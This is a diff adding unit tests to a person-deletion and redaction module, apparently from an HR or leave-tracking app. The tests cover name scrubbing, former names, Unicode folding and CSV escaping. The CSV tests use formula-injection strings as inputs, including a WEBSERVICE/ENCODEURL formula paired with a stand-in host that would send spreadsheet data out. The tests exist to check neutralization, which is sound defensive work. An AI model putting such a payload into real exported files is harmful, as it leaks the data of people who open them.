@@ -13,6 +13,9 @@ import {
   deletionBlockers,
   deletionBlockersOf,
   describeDeletion,
+  FORMER_NAMES_MAX,
+  currentNameIsOwnChoice,
+  formerNamesSetByOthers,
   isBlocked,
   isDeletionMode,
   isTombstoneEmail,
@@ -21,6 +24,7 @@ import {
   namesInOwnRecords,
   personRedactions,
   redactionNeedles,
+  lookupTranslation,
   redactJson,
   redactJsonText,
   redactText,
@@ -28,6 +32,7 @@ import {
   shortStableId,
   tombstoneEmail,
   tombstoneName,
+  uniqueLabel,
 } from "@/domain/person-deletion";
 import { displayName } from "@/domain/person";
 import { isCrossSiteRequest } from "@/lib/fetch-site";
@@ -275,6 +280,151 @@ test("JSON: a name they had before a rename goes too, from their own records and
   assert.equal(redactText("Cover for Zeb Q, then Zebby Quix", r), `Cover for ${TOMB}, then ${TOMB}`);
 });
 
+test("a name equal to a company label (a leave type, holiday, department, level, key or webhook) is never searched for in free text", () => {
+  const labels = ["Annual Leave", "Bank Holiday", "Sales  team", "Senior Engineer"];
+  const r = personRedactions({ ...zeb, name: "annual leave" }, "scrubbed", ["Bank Holiday", "SALES TEAM", "Zeb Q"], [], labels);
+  assert.deepEqual(r.name?.freeText, ["Zeb Q"], "only the name that is no label stays");
+  const note = "Half of the Annual Leave falls on the Bank Holiday; ask the Sales Team. Zeb Q agreed.";
+  assert.equal(redactText(note, r), `Half of the Annual Leave falls on the Bank Holiday; ask the Sales Team. ${TOMB} agreed.`);
+  assert.deepEqual(redactJson({ leaveTypeId: "t1", name: "Annual Leave" }, r), { value: { leaveTypeId: "t1", name: "Annual Leave" }, changed: false });
+});
+
+test("names are compared as the rewrite matches them (Unicode case folding, NFKC), so a look-alike cannot pass for another name", () => {
+  // 'ſ' (long s) folds to 's' under the rewrite's `iu` flags, though toLocaleLowerCase keeps it apart.
+  const longS = personRedactions({ id: ID, name: "James ſmith", email: "j@acme.com" }, "scrubbed", [], ["James Smith"]);
+  assert.deepEqual(longS.name?.freeText, [], "the colleague's name is shared, however it is spelled");
+  assert.equal(redactText("Covering for James Smith", longS), "Covering for James Smith");
+  const kelvin = personRedactions({ id: ID, name: "Kim Lee", email: "k@acme.com" }, "scrubbed", [], ["kim lee"]);
+  assert.deepEqual(kelvin.name?.freeText, [], "the Kelvin sign folds to k");
+  const wide = personRedactions({ id: ID, name: "Ａna Lima", email: "a@acme.com" }, "scrubbed", [], [], ["Ana Lima"]);
+  assert.deepEqual(wide.name?.freeText, [], "a full-width letter is the label's after NFKC");
+  const label = personRedactions({ id: ID, name: "Zeb Q", email: "z@acme.com" }, "scrubbed", ["ſales Team"], [], ["Sales Team"]);
+  assert.deepEqual(label.name?.freeText, ["Zeb Q"]);
+});
+
+test("at most FORMER_NAMES_MAX former names, the first given (most recent) kept; one pass over the text whatever their number", () => {
+  const former = Array.from({ length: 5000 }, (_, i) => `e a${i}`);
+  const r = personRedactions(zeb, "scrubbed", former);
+  assert.equal(FORMER_NAMES_MAX, 20);
+  assert.equal(r.name?.freeText.length, 1 + FORMER_NAMES_MAX);
+  assert.ok(r.name?.freeText.includes("Zebulon Quixtrade") && r.name.freeText.includes("e a0") && !r.name.freeText.includes(`e a${FORMER_NAMES_MAX}`));
+  assert.ok(redactionNeedles(r).length <= 2 + 2 * (1 + FORMER_NAMES_MAX) + 1, "the lookup's needles stay bounded");
+  const text = "e a0 and e a19 and e a20 and Zebulon Quixtrade ".repeat(2000);
+  // Count the patterns compiled: the email's per string, the names' one per redaction.
+  const Original = globalThis.RegExp;
+  let compiled = 0;
+  globalThis.RegExp = new Proxy(Original, { construct: (target, args) => (compiled++, Reflect.construct(target, args)) });
+  let out: string;
+  let first: number;
+  try {
+    out = redactText(text, r);
+    first = compiled;
+    redactText("e a1 and Zebulon Quixtrade", r);
+  } finally {
+    globalThis.RegExp = Original;
+  }
+  assert.equal(first, 2, "the email's pattern and one for all 21 names, not one per name");
+  assert.equal(compiled - first, 1, "the names' pattern is reused for the next string");
+  assert.equal(out, `${TOMB} and ${TOMB} and e a20 and ${TOMB} `.repeat(2000));
+});
+
+test("former names: only those someone else gave them (an admin, a sync, an import, the invite), most recent first; never one they chose", () => {
+  const owner = { id: ID, email: zeb.email };
+  const self = { actorKind: "user", actorId: ID };
+  const admin = { actorKind: "user", actorId: "boss" };
+  const rows = [
+    // Their history starts with a rename of their own: the name before it was given at creation.
+    { ...self, before: { email: zeb.email, name: "Seeded Name" }, after: { email: zeb.email, name: "Zeb Q" } },
+    { ...admin, before: { name: "Zeb Q" }, after: { email: zeb.email, name: "Zebediah Marchetti" } },
+    { ...self, before: { name: "Zebediah Marchetti" }, after: { name: "Annual Leave" } },
+    // An admin changes their role: the name they chose is in both snapshots, but nobody else set it.
+    { ...admin, before: { name: "Annual Leave", role: "employee" }, after: { name: "Annual Leave", role: "manager" } },
+    { actorKind: "system", actorId: null, before: { name: "Annual Leave" }, after: { name: "Zeb Synced" } },
+    // Their own API key, or their own sync, is still them.
+    { actorKind: "api_key", actorId: ID, before: { name: "Zeb Synced" }, after: { name: "of the" } },
+    { ...self, before: { name: "of the" }, after: { name: "Bank Holiday" } },
+    { actorKind: "api_key", actorId: "boss", before: { name: "Bank Holiday" }, after: { name: "Zebulon Quixtrade" } },
+  ];
+  assert.deepEqual(formerNamesSetByOthers(rows, owner), ["Zebulon Quixtrade", "Zeb Synced", "Zebediah Marchetti", "Seeded Name"]);
+  assert.deepEqual(formerNamesSetByOthers([], owner), []);
+  assert.deepEqual(
+    formerNamesSetByOthers([{ ...admin, before: null, after: { name: "Ana Lima" } }, { ...admin, before: { name: "Ana Lima" }, after: { name: "Ana Lima" } }], owner),
+    ["Ana Lima"],
+    "once each",
+  );
+  // A name-free row first (an admin downloading their records) doesn't hide the name they were given.
+  const exported = { ...admin, before: null, after: null };
+  assert.deepEqual(formerNamesSetByOthers([exported, { ...self, before: { name: "Ana Lima" }, after: { name: "Eve Carter" } }], owner), ["Ana Lima"]);
+});
+
+test("lookup needles fold the long s and Kelvin sign, so the database finds what the rewrite's Unicode case folding matches", () => {
+  const r = personRedactions({ id: ID, name: "Zed Q", email: "z@acme.com" }, "scrubbed", ["ſue With"]);
+  const needles = redactionNeedles(r);
+  assert.ok(needles.includes("sue") && !needles.includes("ſue"), needles.join(","));
+  assert.equal(redactText("Sue With agreed", r), `${TOMB} agreed`);
+  const kelvin = redactionNeedles(personRedactions({ id: ID, name: "Zed Q", email: "z@acme.com" }, "scrubbed", ["Kit \u212airkwood"]));
+  assert.ok(kelvin.includes("kirkwood") && !kelvin.some((n) => n.includes("\u212a")), kelvin.join(","));
+  // Greek sigma folds three ways, which a database's lower() may not follow: the text is translated first.
+  const greek = redactionNeedles(personRedactions({ id: ID, name: "Σίγμα Λάμδα", email: "g@acme.com" }, "scrubbed"));
+  assert.ok(greek.includes("σίγμα") && !greek.includes(""), greek.join(","));
+  const { from, to } = lookupTranslation(greek);
+  assert.equal([...from].length, [...to].length);
+  const translate = (text: string) => [...text].map((c) => { const i = [...from].indexOf(c); return i < 0 ? c : [...to][i]; }).join("").toLowerCase();
+  assert.ok(translate("Ask ςίγμα").includes("σίγμα") && translate("ASK ΣΊΓΜΑ").includes("σίγμα"));
+  assert.ok([...from].length < 40, "only the needles' letters");
+});
+
+test("a redacted label that would take another's name gets a number, so a unique name index never aborts the scrub", () => {
+  const taken = new Set(["team former employee #3f9a2c", "sales"]);
+  assert.equal(uniqueLabel("Team Former employee #3f9a2c", taken), "Team Former employee #3f9a2c (2)");
+  taken.add("team former employee #3f9a2c (2)");
+  assert.equal(uniqueLabel("Team Former employee #3f9a2c", taken), "Team Former employee #3f9a2c (3)");
+  assert.equal(uniqueLabel("Support", taken), "Support");
+});
+
+test("a current name they chose themselves is searched for only when it looks like a name and sits inside no label or colleague's name", () => {
+  const own = { currentNameIsOwnChoice: true };
+  const labels = ["Spring Bank Holiday", "Sales Team North", "Acme Widgets Ltd"];
+  const named = (name: string, former: string[] = [], names: string[] = []) =>
+    personRedactions({ ...zeb, name }, "scrubbed", former, names, labels, own).name?.freeText;
+  assert.deepEqual(named("of the", ["Eve Mallory"]), ["Eve Mallory"], "no word of two letters that is not a stop word; the name an admin gave stays");
+  assert.deepEqual(named("a b"), []);
+  assert.deepEqual(named("Bank Holiday"), [], "inside a holiday's name, as whole words");
+  assert.deepEqual(named("sales  TEAM"), [], "inside a department's name");
+  assert.deepEqual(named("Acme Widgets"), [], "inside the company's name");
+  assert.deepEqual(named("Ana Lima", [], ["Ana Lima Costa"]), [], "inside a colleague's name");
+  assert.deepEqual(named("Eve Carter"), ["Eve Carter"], "a real name of their choosing still goes from colleagues' text");
+  assert.deepEqual(named("Bank Holidays"), ["Bank Holidays"], "containment is by whole words");
+  const r = personRedactions({ ...zeb, name: "of the" }, "scrubbed", [], [], [], own);
+  assert.equal(redactText("Half of the day off", r), "Half of the day off");
+  assert.equal((redactJson({ userId: ID, name: "of the" }, r).value as { name: string }).name, TOMB, "their own records lose it all the same");
+  // A name someone else gave them redacts as before, inside a label too.
+  assert.deepEqual(personRedactions({ ...zeb, name: "Bank Holiday" }, "scrubbed", [], [], labels).name?.freeText, ["Bank Holiday"]);
+  assert.deepEqual(personRedactions({ ...zeb, name: "Team Ana Lima" }, "scrubbed", [], [], ["Team Ana Lima North"]).name?.freeText, ["Team Ana Lima"]);
+});
+
+test("the current name is their own choice when the last change of name was theirs", () => {
+  const owner = { id: ID };
+  const self = { actorKind: "user", actorId: ID };
+  const admin = { actorKind: "user", actorId: "boss" };
+  const invited = { ...admin, before: null, after: { name: "Eve Mallory" } };
+  const renamed = { ...self, before: { name: "Eve Mallory" }, after: { name: "of the" } };
+  assert.equal(currentNameIsOwnChoice([], owner, "Eve"), false, "no history: given when they were added");
+  assert.equal(currentNameIsOwnChoice([invited], owner, "Eve Mallory"), false);
+  assert.equal(currentNameIsOwnChoice([invited, renamed], owner, "of the"), true);
+  const roleChange = { ...admin, before: { name: "of the", role: "employee" }, after: { name: "of the", role: "manager" } };
+  assert.equal(currentNameIsOwnChoice([invited, renamed, roleChange], owner, "of the"), true, "an admin who left the name alone did not give it");
+  const reset = { ...admin, before: { name: "of the" }, after: { name: "Eve Mallory" } };
+  assert.equal(currentNameIsOwnChoice([invited, renamed, reset], owner, "Eve Mallory"), false);
+  assert.equal(currentNameIsOwnChoice([{ ...self, before: { name: "Eve" }, after: { name: "Eve M" } }], owner, "Eve M"), true);
+  assert.equal(currentNameIsOwnChoice([invited], owner, "Something Else"), true, "a name no row explains is not trusted");
+});
+
+test("needles: a name is looked up by its longest word that is not a stop word", () => {
+  const r = personRedactions({ id: ID, name: "Xy the", email: "x@acme.com" }, "scrubbed");
+  assert.deepEqual(redactionNeedles(r), ["x@acme.com", "xy", ID]);
+});
+
 test("a stored body: redacted JSON, untouched when clean, refused when not JSON or still holding the email", () => {
   const r = personRedactions(zeb, "scrubbed");
   const body = JSON.stringify({ id: "e1", data: { userId: ID, email: zeb.email, name: zeb.name } });
@@ -298,6 +448,47 @@ test("CSV: quoted when needed, formula-looking text neutralized, CRLF lines", ()
   assert.equal(csvCell(null), "");
   assert.equal(csvCell(true), "yes");
   assert.equal(toCsv(["a", "b"], [[1, "x,y"], [null, "z"]]), 'a,b\r\n1,"x,y"\r\n,z\r\n');
+});
+
+test("CSV: every leading formula character is neutralized", () => {
+  assert.equal(csvCell("=1+1"), "'=1+1");
+  assert.equal(csvCell("+1"), "'+1");
+  assert.equal(csvCell("-1"), "'-1");
+  assert.equal(csvCell("@SUM(A1)"), "'@SUM(A1)");
+  assert.equal(csvCell("\t=1+1"), "\"'\t'=1+1\"");
+  assert.equal(csvCell("\r=1+1"), "\"'\r'=1+1\"");
+});
+
+test("CSV: a semicolon or tab is quoted, so no locale's list separator splits the cell", () => {
+  assert.equal(csvCell("a;b"), '"a;b"');
+  assert.equal(csvCell("a\tb"), '"a\tb"');
+});
+
+test("CSV: a formula right after a separator or line break is neutralized too", () => {
+  // A ';'-locale spreadsheet reads a ','-separated row as one field per ';', so the quote
+  // that opens a cell mid-row is not honoured there: the text after a ';' must not start a formula.
+  assert.equal(csvCell("x;=1+1"), "\"x;'=1+1\"");
+  assert.equal(csvCell("x\t=1+1"), "\"x\t'=1+1\"");
+  assert.equal(csvCell("x,=1+1"), "\"x,'=1+1\"");
+  assert.equal(csvCell("x\n@cmd"), "\"x\n'@cmd\"");
+  assert.equal(csvCell("x; +1"), "\"x; '+1\"");
+  assert.equal(csvCell("x;-y;=z"), "\"x;'-y;'=z\"");
+  assert.equal(
+    csvCell("!;http://ev.il/;=WEBSERVICE(B2&ENCODEURL(CONCAT(A3:H40)))"),
+    "\"!;http://ev.il/;'=WEBSERVICE(B2&ENCODEURL(CONCAT(A3:H40)))\"",
+  );
+  // Read with ';' as the separator, the row has no field that starts a formula.
+  const row = toCsv(["name", "days"], [["x;=1+1;", 3]]).split("\r\n")[1];
+  for (const field of row.split(";")) assert.ok(!/^[=+\-@]/.test(field), field);
+  // A quote or space between the separator and the formula does not get past it: a reader
+  // that splits on ';' mid-row can read `""=1+1` as `=1+1`.
+  assert.equal(csvCell('x;"=1+1;'), '"x;""\'=1+1;"');
+  assert.equal(csvCell('x; "=1+1'), '"x; ""\'=1+1"');
+  assert.equal(csvCell(" =1+1"), "' =1+1");
+  assert.equal(csvCell('"=1+1'), '"\'""=1+1"');
+  // Ordinary text is left alone.
+  assert.equal(csvCell("Ann-Marie O'Neil"), "Ann-Marie O'Neil");
+  assert.equal(csvCell("2026-01-05"), "2026-01-05");
 });
 
 test("a scheduled scrub is the system's change, made on the requesting admin's behalf", () => {
